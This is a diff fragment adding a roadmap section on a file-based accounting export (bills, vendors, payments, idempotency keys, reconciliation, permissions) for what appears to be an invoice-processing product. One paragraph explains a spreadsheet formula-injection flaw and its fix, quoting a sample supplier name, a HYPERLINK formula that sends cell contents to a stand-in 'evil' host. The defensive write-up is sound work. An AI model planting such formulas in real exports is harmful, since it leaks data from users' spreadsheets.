+  window. Now filters first.
+
+---
+
+## Phase 5 — Accounting integrations
+
+- **[x] P5.1 Accounting software integration** — built as a **file-based sync
+  boundary**, not a live API connection. `accounting_export.py`,
+  `export_safety.py`, `routes/accounting_routes.py`, four tables (migration
+  `a4d17c92e0b8`), `pages/AccountingExport.jsx` ("Export to accounting" in the
+  sidebar). Tests in `tests/test_accounting_export.py` and
+  `tests/test_export_safety.py`.
+
+  **Why files, and what that does and does not give.** A live connection
+  means holding OAuth tokens that can write to a company's books, a provider
+  picked on a guess, and an integration that cannot be exercised without the
+  provider's sandbox and a developer app only the product owner can register.
+  What the roadmap actually asked for was the *boundary* — what is sent, how it
+  cannot be sent twice, whether it arrived, what happens on failure — and that
+  is the same problem with a file as with an API, solved the same way. If a
+  live connector is wanted later it plugs into this: the batch, eligibility,
+  idempotency and reconciliation stay, and only the transport changes.
+
+  | Roadmap asked for | Built as |
+  |---|---|
+  | outbound mapping: supplier → vendor, invoice → bill, payment → bill payment | `vendors`, `bills`, `payments` exports; category → account mapping per organization |
+  | an idempotency key per pushed record | `accounting_export_items.live_key`, a **unique index** — see below |
+  | reconciliation of what was pushed against what the remote accepted | upload the accounting system's own bills report; each exported bill is found or missing |
+  | a failure queue | a bill found missing is released (`live_key` cleared) and reappears as exportable; a whole batch can be voided |
+
+  **Decisions worth keeping.**
+
+  * *Idempotency is a database constraint, not a check.* `live_key` is
+    `<type>:<id>` while the export holding a record stands and NULL once it is
+    voided or the record is reported missing; a unique index means a record can
+    be in at most one standing export. A double-click or two racing requests
+    cannot put one invoice in two files because the second INSERT fails — there
+    is no gap between "has this been exported?" and "record that it was". There
+    is a test that goes round the application and inserts the duplicate
+    directly, and one that simulates the race with a stale eligibility list.
+  * *Only books-ready invoices go, and the rest say why.* Held back: needs
+    approval (only where a rule actually covers it — most spend needs no
+    signature), disagrees with its purchase order, disputed, failed validation,
+    missing a number/date/total/currency, an impossible VAT figure, or a
+    duplicate bill number. "Not exported" with no reason looks like a bug;
+    "needs approval" looks like the system working. Already-exported is a
+    count, not a problem.
+  * *Every bill balances.* Lines are forced to sum to the invoice's net total,
+    VAT is allocated across lines exactly to the cent (the rounding remainder
+    goes on the last line rather than each share being rounded and hoped), and
+    an itemisation gap — or a tax-inclusive line column, which would book VAT
+    twice — becomes a labelled adjustment line. A bill never reaches the books
+    at a different total from its invoice.
+  * *Nothing is exported until accounts are mapped.* Bill lines need an expense
+    account, the names are different for every business, and a file whose
+    accounts do not exist in the target system is rejected wholesale. No
+    default is invented.
+  * *No payment details in any file*, whatever the format or permission. A test
+    runs every kind and format with a supplier whose account number and bank
+    are on file and scans the output.
+  * *The file is stored and re-downloadable byte for byte*, with its SHA-256,
+    rather than regenerated — regenerating produces what the data says now, and
+    "the file we sent" stops being something anybody can point at.
+  * *Voiding is deletion-grade authority* (`documents:delete`). It is the one
+    action here that can cause a double posting: if the first file WAS
+    imported, handing its invoices back and exporting again creates duplicates.
+    It requires a reason, and the button says what it does at the point of use.
+  * *Permissions follow what each action can do to somebody's books*: producing
+    a file is `documents:export`; choosing which accounts spend is booked
+    against is `organization:settings`.
+
+  **What was found on the way.** The existing CSV and XLSX exports wrote text
+  from documents verbatim, and openpyxl turns any string starting with `=` into
+  a live formula cell, so a supplier named `=HYPERLINK("http://evil/?x="&A1,…)`
+  was a formula in your spreadsheet. The text in those files comes out of
+  documents anybody can upload — and, since the inbox shipped, documents anybody
+  on an allow-list can email in. `export_safety.py` fixes it for every export:
+  CSV cells get the standard leading quote, XLSX cells keep their text and are
+  typed as strings (verified by writing a hostile workbook, reopening it, and
+  checking the cell type and that the raw XML contains no `<f>` element). Plain
+  numbers held as text (`-12.50`) are deliberately left alone, since prefixing
+  them would corrupt every negative figure in the file.
+
+  **What is NOT verified, stated plainly.**
+
+  * The **QuickBooks, Xero and Zoho column headings** follow each product's
+    bill-import template as we understand it and have **not been checked
+    against a current import screen**. They are table-driven, so a wrong
+    heading is a one-line fix, and the screen marks them "check headings" and
+    says so before the first import. The `generic` layout is ours and exact.
+    Payments and suppliers exist only in `generic`, because we do not claim to
+    know the other products' templates for them.
+  * Reconciliation matches on bill number (and vendor where the report has a
+    vendor column). It has been tested against differently-headed, differently
+    delimited reports, not against a real export from each product.
+
+  **Deliberately not built:** OAuth connectors, automatic pushing, and
+  bill-payment posting (withholding tax makes a payment's accounting entry
+  something an accountant should decide, and the payments register carries what
+  they need). All of that remains possible on top of this boundary.
 ---
 
 ## Cross-cutting requirements (apply to every step above)
